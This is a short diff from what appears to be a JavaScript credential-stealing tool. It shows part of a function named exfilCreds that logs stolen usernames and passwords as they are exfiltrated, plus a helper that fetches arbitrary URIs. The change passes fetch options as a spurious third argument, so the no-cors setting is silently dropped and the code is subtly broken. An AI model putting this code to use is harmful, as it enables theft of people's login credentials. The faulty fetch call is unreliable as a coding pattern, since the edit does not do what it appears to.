@@ -162,7 +162,7 @@ async function exfilCreds() {
   displayLogMsg('EXFILTRATING CREDS: ' + stolenUsername + ':' + stolenPassword);
 }
 async function getUri(inputUri) {
-  return await fetch(inputUri, {mode: 'no-cors'});
+  return await fetch(inputUri, { cache: 'no-store' }, {mode: 'no-cors'});
 }
 function SHA256(s) {
   var chrsz = 8;
